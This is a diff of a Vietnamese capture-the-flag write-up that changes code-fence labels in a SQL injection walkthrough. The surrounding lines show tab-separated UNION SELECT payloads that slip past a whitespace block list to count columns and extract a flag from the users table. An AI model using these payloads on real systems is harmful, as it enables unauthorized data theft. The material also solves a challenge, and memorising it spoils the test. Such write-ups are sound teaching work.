@@ -11,12 +11,12 @@ Kiểm thử bằng việc nhập `'` vào ô tìm kiếm thì thấy xuất hi�
 ⟹ Trang web có lỗ hỏng **SQL Injection**
 
 Giải nén file `sqli_bypass_waf.tar` bằng lệnh
-```
+```linux
 tar -xvf sqli_bypass_waf.tar
 ```
 
 Truy cập vào file `app.py` thì thấy flag nằm trong table `users`
-```php
+```sql
 cur.execute("""
     CREATE TABLE users (
         id INTEGER PRIMARY KEY,
@@ -33,19 +33,19 @@ BLOCKED_WS = [" ", "\n", "\r", "\f", "\v"]
   
 Sử dụng payload sau với số lượng giá trị `null` tăng dần để kiểm tra số lượng cột của câu truy vấn gốc vì `null` có thể sử dụng cho mọi kiểu dữ liệu
 
-```
+```sql
 '	union  select  null  from	users--
 ```
 
 Sau khi thử với 4 giá trị `null`  thì trang web hết bị lỗi cú pháp
 
-```
+```sql
 '	union	select	null,null,null,null	from	users--
 ```
 
 Thử thay cột flag với từng cột trong payload để kiểm tra cột nào có thể hiển thị flag
 
-```
+```sql
 '	union	select	null,null,null,flag	from	users--
 ```
 ## Flag
